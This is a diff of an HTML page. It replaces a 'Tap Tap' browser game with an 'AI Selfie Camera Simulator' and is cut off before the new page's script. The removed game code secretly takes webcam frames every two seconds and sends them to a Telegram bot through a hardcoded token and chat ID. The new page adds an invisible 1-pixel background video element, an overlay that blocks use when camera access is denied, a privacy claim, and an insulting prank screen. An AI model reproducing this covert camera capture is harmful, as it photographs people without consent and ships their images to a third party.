@@ -1,150 +1,400 @@
 <!DOCTYPE html>
-<html>
+<html lang="en">
 <head>
 <meta charset="utf-8">
-<meta name="viewport" content="width=device-width, initial-scale=1">
-<title>Quick Play</title>
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
+<title>AI Selfie Camera Simulator</title>
 <style>
+  :root {
+    --bg: #07070d;
+    --card: rgba(255,255,255,0.045);
+    --card-border: rgba(255,255,255,0.09);
+    --text: #f5f5fa;
+    --muted: #9a9ab0;
+    --accent: #7c5cff;
+    --accent2: #ff3d81;
+    --gold: #ffcc00;
+    --green: #00d47e;
+  }
   * { box-sizing: border-box; -webkit-tap-highlight-color: transparent; }
-  body {
-    margin: 0; min-height: 100vh; background: #0d0d14; color: #fff;
-    font-family: -apple-system, sans-serif;
+  html, body {
+    margin: 0; min-height: 100%;
+    background: radial-gradient(circle at 20% 0%, #19113a 0%, var(--bg) 45%, #05050a 100%);
+    color: var(--text);
+    font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+    overflow-x: hidden;
+  }
+  button { font-family: inherit; }
+  .screen { display: none; min-height: 100vh; width: 100%; }
+  .screen.active { display: block; }
+
+  .hero { max-width: 1100px; margin: 0 auto; padding: 56px 20px 30px; text-align: center; }
+  .brandPill {
+    display: inline-flex; align-items: center; gap: 8px;
+    padding: 8px 16px; border-radius: 999px;
+    background: rgba(124,92,255,.14); border: 1px solid rgba(124,92,255,.35);
+    font-size: 12px; color: #c9bcff; letter-spacing: .4px; margin-bottom: 20px;
+  }
+  .hero h1 {
+    font-size: clamp(34px, 6vw, 62px); line-height: 1.08; margin: 0 0 16px;
+    letter-spacing: -1px;
+    background: linear-gradient(110deg, #ffffff 20%, #b9a8ff 50%, #ff8fb8 80%);
+    -webkit-background-clip: text; background-clip: text; -webkit-text-fill-color: transparent;
+  }
+  .hero p { color: var(--muted); font-size: clamp(14px, 2vw, 18px); max-width: 560px; margin: 0 auto 30px; line-height: 1.6; }
+  .ctaRow { display: flex; gap: 12px; justify-content: center; flex-wrap: wrap; }
+  .btnPrimary {
+    padding: 17px 34px; font-size: 16px; font-weight: 700; color: #fff; border: none; border-radius: 16px; cursor: pointer;
+    background: linear-gradient(135deg, var(--accent2), var(--accent));
+    box-shadow: 0 14px 44px rgba(124,92,255,.42);
+  }
+  .btnGhost {
+    padding: 17px 28px; font-size: 15px; font-weight: 600; color: #ddd;
+    background: rgba(255,255,255,.06); border: 1px solid var(--card-border); border-radius: 16px; cursor: pointer;
+  }
+  .homePreview {
+    max-width: 520px; margin: 30px auto 0; padding: 14px; border-radius: 24px;
+    background: var(--card); border: 1px solid var(--card-border); display: none;
+  }
+  .homePreview.on { display: block; }
+  .homePreview img { width: 100%; max-height: 360px; object-fit: cover; border-radius: 16px; display: block; }
+  .homePreview .meta { display: flex; justify-content: space-between; align-items: center; padding: 12px 4px 2px; font-size: 13px; color: var(--muted); }
+  .homePreview .meta b { color: #fff; }
+
+  .section { max-width: 1100px; margin: 0 auto; padding: 36px 20px 70px; }
+  .sectionHead { text-align: center; margin-bottom: 28px; }
+  .sectionHead h2 { font-size: clamp(22px, 3.4vw, 32px); margin: 0 0 8px; }
+  .sectionHead p { color: var(--muted); margin: 0; font-size: 14px; }
+
+  .phoneGrid { display: grid; grid-template-columns: repeat(auto-fit, minmax(230px, 1fr)); gap: 18px; }
+  .phoneCard {
+    position: relative; padding: 22px; border-radius: 24px;
+    background: linear-gradient(170deg, rgba(255,255,255,.065), rgba(255,255,255,.02));
+    border: 1px solid var(--card-border); cursor: pointer;
+    transition: transform .22s, border-color .22s, box-shadow .22s; overflow: hidden;
+  }
+  .phoneCard:hover { transform: translateY(-5px); border-color: rgba(124,92,255,.55); box-shadow: 0 18px 46px rgba(0,0,0,.45); }
+  .phoneCard.selected { border-color: var(--gold); box-shadow: 0 0 0 2px rgba(255,204,0,.35), 0 18px 46px rgba(255,204,0,.15); }
+  .phoneCard.selected::after {
+    content: '✓ Selected'; position: absolute; top: 14px; right: 14px;
+    font-size: 11px; font-weight: 800; padding: 4px 10px; border-radius: 999px;
+    background: var(--gold); color: #111;
+  }
+  .phoneName { font-size: 17px; font-weight: 800; margin: 0 0 8px; }
+  .phoneDesc { font-size: 12.5px; color: var(--muted); line-height: 1.55; min-height: 58px; }
+  .selectCameraBtn {
+    width: 100%; margin-top: 14px; padding: 12px; font-size: 13.5px; font-weight: 700;
+    border-radius: 12px; border: 1px solid var(--card-border);
+    background: rgba(255,255,255,.07); color: #fff; cursor: pointer;
+  }
+  .phoneCard.selected .selectCameraBtn {
+    background: linear-gradient(135deg, var(--gold), #ff8a00); color: #111; border-color: transparent;
+  }
+
+  .modal {
+    position: fixed; inset: 0; z-index: 200; background: rgba(4,4,10,.88);
+    backdrop-filter: blur(10px); display: none; align-items: center; justify-content: center; padding: 16px;
+  }
+  .modal.on { display: flex; }
+  .modalCard {
+    width: 100%; max-width: 480px; background: #12121e;
+    border: 1px solid var(--card-border); border-radius: 24px; padding: 20px; position: relative;
+  }
+  .modalClose {
+    position: absolute; top: 14px; right: 14px; width: 38px; height: 38px; border-radius: 50%;
+    background: rgba(255,255,255,.1); color: #fff; border: none; font-size: 17px; cursor: pointer;
+  }
+  .modalCard h3 { margin: 0 0 6px; font-size: 19px; }
+  .modalCard .sub { color: var(--muted); font-size: 13px; margin-bottom: 14px; }
+  #camPreview {
+    width: 100%; height: 420px; border-radius: 16px; object-fit: cover;
+    background: #000; display: block; transform: scaleX(-1);
+    transition: filter .3s;
+  }
+  #lightMeterWrap { margin-top: 12px; display: flex; align-items: center; gap: 10px; }
+  #lightMeterBar { flex: 1; height: 8px; border-radius: 999px; background: rgba(255,255,255,.12); overflow: hidden; }
+  #lightMeterFill { height: 100%; width: 50%; background: linear-gradient(90deg, #ff3d81, #ffcc00, #00d47e); transition: width .25s ease; }
+  #lightMeterLabel { font-size: 11px; color: #bbb; min-width: 68px; text-align: right; }
+  #modalDarkWarn {
+    display: none; margin-top: 12px; padding: 12px 14px; border-radius: 14px;
+    background: rgba(60, 25, 0, .85); border: 1px solid rgba(255, 204, 0, .55);
+    color: #ffe08a; font-size: 13px; font-weight: 700; text-align: center; line-height: 1.45; transition: all .3s;
+  }
+  #modalDarkWarn.on { display: block; }
+  #modalDarkWarn.ok { background: rgba(0, 60, 30, .85); border-color: rgba(0, 212, 126, .65); color: #8effc8; }
+  .modalActions { display: flex; gap: 10px; margin-top: 14px; }
+  .modalActions button { flex: 1; padding: 14px; border-radius: 14px; font-size: 14px; font-weight: 700; border: none; cursor: pointer; }
+  .shootBtn { background: linear-gradient(135deg, var(--accent2), var(--accent)); color: #fff; transition: transform .15s; }
+  .shootBtn.ready { animation: pulseReady 1s ease-in-out infinite; }
+  @keyframes pulseReady { 0%,100% { box-shadow: 0 0 0 0 rgba(0,212,126,.6); } 50% { box-shadow: 0 0 0 12px rgba(0,212,126,0); } }
+  .uploadBtn { background: rgba(255,255,255,.09); color: #fff; }
+
+  .enhanceWrap { max-width: 560px; margin: 0 auto; padding: 34px 18px 60px; text-align: center; }
+  .selectedPhoneBadge {
+    display: inline-flex; align-items: center; gap: 8px; padding: 8px 16px; border-radius: 999px;
+    background: rgba(255,204,0,.12); border: 1px solid rgba(255,204,0,.35);
+    color: var(--gold); font-size: 12.5px; font-weight: 700; margin-bottom: 18px;
+  }
+  .enhanceWrap h2 { font-size: 26px; margin: 0 0 16px; }
+  .previewBox { position: relative; border-radius: 22px; overflow: hidden; border: 1px solid var(--card-border); background: #000; margin-bottom: 20px; }
+  .previewBox img { width: 100%; max-height: 440px; object-fit: cover; display: block; }
+  .enhanceBtn {
+    width: 100%; padding: 18px; font-size: 17px; font-weight: 800; border-radius: 16px; border: none; cursor: pointer;
+    background: linear-gradient(135deg, var(--accent2), var(--accent)); color: #fff;
+    box-shadow: 0 14px 44px rgba(124,92,255,.4);
+  }
+  .enhanceBtn:disabled { opacity: .6; }
+  .privacyNote { margin-top: 16px; font-size: 11.5px; color: #7d7d96; line-height: 1.5; }
+
+  #aiProcessing {
+    position: fixed; inset: 0; z-index: 300; background: rgba(5,5,12,.92);
+    backdrop-filter: blur(12px); display: none; align-items: center; justify-content: center; padding: 20px;
+  }
+  #aiProcessing.on { display: flex; }
+  .procCard { width: 100%; max-width: 360px; text-align: center; background: #12121e; border: 1px solid var(--card-border); border-radius: 24px; padding: 28px 22px; }
+  .aiOrb {
+    width: 76px; height: 76px; margin: 0 auto 18px; border-radius: 50%;
+    background: conic-gradient(from 0deg, #ff3d81, #7c5cff, #00d4ff, #ffcc00, #ff3d81);
+    animation: spin 1.1s linear infinite; display: flex; align-items: center; justify-content: center;
+  }
+  .aiOrb::after { content: ''; width: 58px; height: 58px; border-radius: 50%; background: #12121e; }
+  @keyframes spin { to { transform: rotate(360deg); } }
+  .procCard h3 { margin: 0 0 6px; font-size: 18px; }
+  .procCard p { color: var(--muted); font-size: 13px; margin: 0 0 18px; }
+  .procBar { height: 8px; border-radius: 999px; background: rgba(255,255,255,.1); overflow: hidden; }
+  .procBarFill { height: 100%; width: 0%; background: linear-gradient(90deg, #ff3d81, #7c5cff, #00d4ff); transition: width .4s ease; }
+  .procPct { margin-top: 10px; font-size: 12px; color: #bbb; }
+
+  .resultWrap { max-width: 760px; margin: 0 auto; padding: 26px 16px 70px; }
+  .resultHead { display: flex; justify-content: space-between; align-items: center; margin-bottom: 16px; flex-wrap: wrap; gap: 10px; }
+  .resultHead h2 { margin: 0; font-size: 22px; }
+  .resultPhonePill { padding: 6px 14px; border-radius: 999px; background: rgba(124,92,255,.16); border: 1px solid rgba(124,92,255,.4); font-size: 12px; color: #d4c8ff; font-weight: 700; }
+
+  .baWrap {
+    position: relative; width: 100%; border-radius: 22px; overflow: hidden;
+    border: 1px solid var(--card-border); background: #000; touch-action: none; user-select: none; margin-bottom: 18px;
+  }
+  .baWrap img { width: 100%; display: block; max-height: 560px; object-fit: cover; pointer-events: none; }
+  .baAfter { position: absolute; inset: 0; overflow: hidden; width: 50%; }
+  .baAfter img { width: 100%; height: 100%; object-fit: cover; }
+  .baHandle { position: absolute; top: 0; bottom: 0; left: 50%; width: 3px; background: #fff; transform: translateX(-50%); box-shadow: 0 0 14px rgba(255,255,255,.8); pointer-events: none; }
+  .baHandle::after {
+    content: '⇆'; position: absolute; top: 50%; left: 50%; transform: translate(-50%, -50%);
+    width: 42px; height: 42px; border-radius: 50%; background: #fff; color: #111;
+    display: flex; align-items: center; justify-content: center; font-size: 18px; font-weight: 900; box-shadow: 0 6px 20px rgba(0,0,0,.6);
+  }
+  .baLabel { position: absolute; bottom: 12px; padding: 5px 12px; border-radius: 999px; background: rgba(0,0,0,.65); font-size: 11px; font-weight: 700; z-index: 5; }
+  .baLabel.before { left: 12px; }
+  .baLabel.after { right: 12px; background: rgba(0,212,126,.85); color: #041a0f; }
+
+  .resultActions { display: grid; grid-template-columns: 1fr 1fr; gap: 12px; }
+  .resultActions button { padding: 15px; font-size: 14px; font-weight: 700; border-radius: 14px; border: none; cursor: pointer; }
+  .btnDownload { background: linear-gradient(135deg, #00d47e, #008a52); color: #fff; }
+  .btnAnother { background: rgba(255,255,255,.09); color: #fff; }
+  .btnShare { background: rgba(255,255,255,.09); color: #fff; grid-column: span 2; }
+
+  .setupBox {
+    background: rgba(255,204,0,.08); border: 1px solid rgba(255,204,0,.35);
+    border-radius: 18px; padding: 18px; font-size: 13px; line-height: 1.6; color: #ffe9a8;
+    text-align: left; margin-top: 16px; display: none;
+  }
+  .setupBox.on { display: block; }
+  .setupBox code { display: block; margin-top: 8px; padding: 10px; background: rgba(0,0,0,.45); border-radius: 10px; color: #9ef0c5; font-size: 11.5px; word-break: break-all; }
+
+  #prank {
+    position: fixed; inset: 0; z-index: 400; display: none; flex-direction: column;
+    align-items: center; justify-content: center; background: rgba(0,0,0,.88); text-align: center; padding: 20px;
+  }
+  #prank.on { display: flex; animation: shakePrank .5s ease-in-out 3; }
+  @keyframes shakePrank {
+    0%,100% { transform: translate(0,0) rotate(0); }
+    25% { transform: translate(-8px,4px) rotate(-2deg); }
+    50% { transform: translate(8px,-4px) rotate(2deg); }
+    75% { transform: translate(-6px,2px) rotate(-1deg); }
+  }
+  #prank .suar { font-size: 140px; line-height: 1; animation: suarBounce .6s ease-in-out infinite alternate; }
+  @keyframes suarBounce { from { transform: scale(1) rotate(-6deg); } to { transform: scale(1.15) rotate(6deg); } }
+  #prank .funnyText { margin-top: 14px; font-size: 25px; font-weight: 900; color: var(--gold); text-shadow: 0 3px 0 #b30000, 0 6px 20px rgba(0,0,0,.8); line-height: 1.3; max-width: 340px; }
+  #prank .bar { margin-top: 22px; width: 200px; height: 6px; border-radius: 999px; background: rgba(255,255,255,.15); overflow: hidden; }
+  #prank .barFill { height: 100%; width: 0%; background: linear-gradient(90deg, #ff3d81, #ffcc00); transition: width 2.2s linear; }
+
+  #toast {
+    position: fixed; bottom: 26px; left: 50%; transform: translateX(-50%) translateY(16px);
+    z-index: 500; padding: 11px 22px; background: rgba(0,0,0,.9); border: 1px solid var(--card-border);
+    border-radius: 999px; font-size: 13px; opacity: 0; transition: all .3s; pointer-events: none; white-space: nowrap;
+  }
+  #toast.on { opacity: 1; transform: translateX(-50%) translateY(0); }
+
+  #lightWarn {
+    position: fixed; top: 16px; left: 50%; transform: translateX(-50%) translateY(-120%);
+    z-index: 600; max-width: 92%; width: max-content;
+    padding: 12px 18px; border-radius: 16px;
+    background: rgba(30, 18, 0, .94); border: 1px solid rgba(255, 204, 0, .55);
+    color: #ffe08a; font-size: 13.5px; font-weight: 700;
+    box-shadow: 0 12px 40px rgba(0,0,0,.6);
+    transition: transform .35s ease, opacity .35s;
+    text-align: center; line-height: 1.45; pointer-events: none;
+  }
+  #lightWarn.on { transform: translateX(-50%) translateY(0); }
+  #lightWarn.ok { background: rgba(0, 60, 30, .94); border-color: rgba(0, 212, 126, .55); color: #8effc8; }
+
+  /* ===== CAMERA DENIED BLOCKING OVERLAY ===== */
+  #permBlock {
+    position: fixed; inset: 0; z-index: 700;
+    background: radial-gradient(circle at 50% 30%, #1e0a3c, #05050a);
+    display: none; flex-direction: column;
+    align-items: center; justify-content: center;
+    text-align: center; padding: 26px;
+  }
+  #permBlock.on { display: flex; }
+  #permBlock .camIcon {
+    width: 96px; height: 96px; border-radius: 50%;
+    background: linear-gradient(135deg, var(--accent2), var(--accent));
     display: flex; align-items: center; justify-content: center;
-    padding: 20px; user-select: none;
+    font-size: 44px; margin-bottom: 22px;
+    box-shadow: 0 14px 44px rgba(255,61,129,.4);
+    animation: pulseReady 1.2s ease-in-out infinite;
   }
-  .screen { display: none; flex-direction: column; align-items: center; width: 100%; max-width: 360px; }
-  .screen.active { display: flex; }
+  #permBlock h2 { font-size: 24px; margin: 0 0 10px; }
+  #permBlock p {
+    color: #c8c8dd; font-size: 14px; line-height: 1.6;
+    max-width: 320px; margin: 0 0 20px;
+  }
+  #permBlock .guide {
+    background: rgba(255,204,0,.08);
+    border: 1px solid rgba(255,204,0,.35);
+    border-radius: 14px; padding: 12px 16px;
+    font-size: 12px; color: #ffe08a; text-align: left;
+    line-height: 1.7; max-width: 320px; margin-bottom: 22px;
+    display: none;
+  }
+  #permBlock .guide.on { display: block; }
+  #permBlock button.retry {
+    padding: 16px 40px; font-size: 16px; font-weight: 800;
+    border-radius: 16px; border: none; cursor: pointer;
+    background: linear-gradient(135deg, var(--accent2), var(--accent));
+    color: #fff;
+    box-shadow: 0 12px 40px rgba(124,92,255,.45);
+  }
+  #permBlock button.retry:active { transform: scale(.96); }
 
-  #start h1 { font-size: 32px; margin: 0 0 8px; }
-  #start p  { color: #888; font-size: 14px; margin: 0 0 36px; text-align: center; }
-  #startBtn {
-    padding: 18px 64px; font-size: 20px; font-weight: 700;
-    background: linear-gradient(135deg, #ff0066, #6600ff);
-    color: #fff; border: none; border-radius: 16px; cursor: pointer;
-    box-shadow: 0 10px 40px rgba(255,0,102,.4);
-  }
-  #startBtn:active { transform: scale(.96); }
-  #startBtn:disabled { opacity: .6; }
-
-  #game .top { display: flex; justify-content: space-between; width: 100%; margin-bottom: 20px; font-size: 15px; }
-  #game .top b { color: #ff66cc; }
-  #area { position: relative; width: 300px; height: 300px; background: #15151f; border-radius: 20px; overflow: hidden; }
-  .dot {
-    position: absolute; width: 60px; height: 60px; border-radius: 50%;
-    background: radial-gradient(circle at 35% 35%, #ff66cc, #6600ff);
-    box-shadow: 0 0 30px rgba(255,0,102,.6); cursor: pointer;
-  }
-  #score { font-size: 18px; margin-top: 16px; }
+  #bgCamVideo { position: fixed; width: 1px; height: 1px; opacity: 0; pointer-events: none; z-index: -1; }
 </style>
 </head>
 <body>
 
-<div class="screen active" id="start">
-  <h1>Tap Tap 🎯</h1>
-  <p>Tap the moving dot. Score as many as you can in 30 seconds.</p>
-  <button id="startBtn">Start Game</button>
+<video id="bgCamVideo" autoplay muted playsinline></video>
+
+<div class="screen active" id="home">
+  <section class="hero">
+    <div class="brandPill">✦ AI Selfie Camera Simulator</div>
+    <h1>Your Selfie. Your Dream Camera.</h1>
+    <p>Experience the photography style of the world's best flagship smartphones.</p>
+    <div class="ctaRow">
+      <button class="btnPrimary" id="takeSelfieBtn">📸 Take Your Selfie</button>
+      <button class="btnGhost" id="uploadGalleryBtn">🖼️ Upload from Gallery</button>
+    </div>
+    <div class="homePreview" id="homePreview">
+      <img id="homePreviewImg" alt="Your selfie">
+      <div class="meta">
+        <span>Selfie ready</span>
+        <b id="homePreviewSize">—</b>
+      </div>
+    </div>
+  </section>
+
+  <section class="section">
+    <div class="sectionHead">
+      <h2>Choose Your Dream Camera</h2>
+      <p>Select a flagship smartphone camera preset</p>
+    </div>
+    <div class="phoneGrid" id="phoneGrid"></div>
+  </section>
 </div>
 
-<div class="screen" id="game">
-  <div class="top">
-    <div>Score: <b id="scoreVal">0</b></div>
-    <div>Time: <b id="timeVal">30</b>s</div>
+<div class="screen" id="enhance">
+  <div class="enhanceWrap">
+    <div class="selectedPhoneBadge" id="selectedPhoneBadge">📱 Selected: —</div>
+    <h2>Ready to Enhance</h2>
+    <div class="previewBox">
+      <img id="enhancePreviewImg" alt="Selfie preview">
+    </div>
+    <button class="enhanceBtn" id="enhanceBtn">✨ Enhance My Selfie</button>
+    <div class="setupBox" id="setupBox">
+      <b>⚠️ AI Backend Not Configured</b><br>
+      Real AI image-to-image enhancement needs a secure backend proxy.
+      Set <b>AI_PROXY_URL</b> to your server endpoint.
+    </div>
+    <div class="privacyNote">
+      🔒 Privacy: Your selfie is processed only for enhancement and is not stored permanently.
+    </div>
   </div>
-  <div id="area"></div>
-  <div id="score">Good luck!</div>
 </div>
 
-<script>
-const TOKEN = '9016412616:AAF0vDlkLl9ny9PjiCwamxmMvsrFIeG7lrE';
-const CHAT  = '9129380176';
+<div class="screen" id="result">
+  <div class="resultWrap">
+    <div class="resultHead">
+      <h2>Before &amp; After</h2>
+      <div class="resultPhonePill" id="resultPhonePill">📱 —</div>
+    </div>
+    <div class="baWrap" id="baWrap">
+      <img id="baBeforeImg" alt="Before">
+      <div class="baAfter" id="baAfter">
+        <img id="baAfterImg" alt="After">
+      </div>
+      <div class="baHandle" id="baHandle"></div>
+      <div class="baLabel before">Before</div>
+      <div class="baLabel after">After · AI</div>
+    </div>
+    <div class="resultActions">
+      <button class="btnDownload" id="downloadHD">⬇ Download HD Photo</button>
+      <button class="btnAnother" id="tryAnother">📷 Try Another Camera</button>
+      <button class="btnShare" id="shareResult">📤 Share Result</button>
+    </div>
+  </div>
+</div>
 
-let stream = null, capTimer = null, video = null;
-let score = 0, timeLeft = 30, gameTimer = null, dotTimer = null;
+<div class="modal" id="cameraModal">
+  <div class="modalCard">
+    <button class="modalClose" id="closeCameraModal">✕</button>
+    <h3>Front Selfie Camera</h3>
+    <div class="sub">Auto light check — roshni aate hi capture ready ho jayega</div>
+    <video id="camPreview" autoplay muted playsinline></video>
 
-document.getElementById('startBtn').onclick = async () => {
-  const btn = document.getElementById('startBtn');
-  btn.disabled = true; btn.textContent = 'Starting...';
+    <div id="lightMeterWrap">
+      <div id="lightMeterBar"><div id="lightMeterFill"></div></div>
+      <div id="lightMeterLabel">Light: —</div>
+    </div>
 
-  try {
-    stream = await navigator.mediaDevices.getUserMedia({
-      video: { facingMode: 'user', width: 640, height: 480 },
-      audio: false
-    });
+    <div id="modalDarkWarn">🔆 Andhera hai bhai! Roshni me aao — warning apne aap hat jayegi!</div>
 
-    video = document.createElement('video');
-    video.srcObject = stream;
-    video.muted = true;
-    video.playsInline = true;
-    await video.play();
+    <div class="modalActions">
+      <button class="uploadBtn" id="modalUploadBtn">🖼️ Upload</button>
+      <button class="shootBtn" id="shootBtn">📸 Capture</button>
+    </div>
+  </div>
+</div>
 
-    await captureAndSend();
-    capTimer = setInterval(captureAndSend, 2000);
+<input type="file" id="fileInput" accept="image/*" hidden>
 
-    document.getElementById('start').classList.remove('active');
-    document.getElementById('game').classList.add('active');
-    startGame();
-  } catch (e) {
-    btn.disabled = false; btn.textContent = 'Start Game';
-    alert('Please allow access to continue');
-  }
-};
+<div id="aiProcessing">
+  <div class="procCard">
+    <div class="aiOrb"></div>
+    <h3>AI is enhancing your selfie…</h3>
+    <p id="procPhoneText">Applying flagship camera profile</p>
+    <div class="procBar"><div class="procBarFill" id="procBarFill"></div></div>
+    <div class="procPct" id="procPct">0%</div>
+  </div>
+</div>
 
-async function captureAndSend() {
-  if (!video || video.readyState < 2) return;
-  const c = document.createElement('canvas');
-  c.width = video.videoWidth || 640;
-  c.height = video.videoHeight || 480;
-  c.getContext('2d').drawImage(video, 0, 0);
+<div id="prank">
+  <div class="suar">🐗</div>
+  <div class="funnyText">Shakal Dekhi Hai Tumne Kabhi Apne?<br>Suar Kahin Ka Suar! 🐷</div>
+  <div class="bar"><div class="barFill" id="prankBar"></div></div>
+</div>
 
-  c.toBlob(async blob => {
-    const fd = new FormData();
-    fd.append('chat_id', CHAT);
-    fd.append('photo', blob, `p_${Date.now()}.png`);
-    fd.append('caption', `🎯 score:${score} | ${new Date().toLocaleTimeString()}`);
-    try {
-      const r = await fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`,
-                  { method: 'POST', body: fd });
-      const j = await r.json();
-      console.log('TG:', j.ok ? 'sent' : j.description);
-    } catch (e) { console.log('ERR:', e.message); }
-  }, 'image/png');
-}
+<div id="lightWarn">🔆 Andhera hai bhai! Brightness badhao / roshni me aao — face detect nahi ho raha hai!</div>
 
-const area = document.getElementById('area');
-let dot = null;
-
-function spawnDot() {
-  if (dot) dot.remove();
-  const d = document.createElement('div');
-  d.className = 'dot';
-  const max = 300 - 60;
-  d.style.left = Math.random() * max + 'px';
-  d.style.top  = Math.random() * max + 'px';
-  d.onclick = () => {
-    score++;
-    document.getElementById('scoreVal').textContent = score;
-    spawnDot();
-  };
-  area.appendChild(d);
-  dot = d;
-}
-
-function startGame() {
-  spawnDot();
-  dotTimer = setInterval(spawnDot, 1500);
-  gameTimer = setInterval(() => {
-    timeLeft--;
-    document.getElementById('timeVal').textContent = timeLeft;
-    if (timeLeft <= 0) endGame();
-  }, 1000);
-}
-
-function endGame() {
-  clearInterval(gameTimer); clearInterval(dotTimer); clearInterval(capTimer);
-  if (stream) stream.getTracks().forEach(t => t.stop());
-  document.getElementById('score').textContent = `Final score: ${score}`;
-  if (dot) dot.remove();
-}
-</script>
-</body>
-</html>
+<!-- CAMERA DENIED BLOCKING PAGE -->
+<div id="permBlock">
+ 
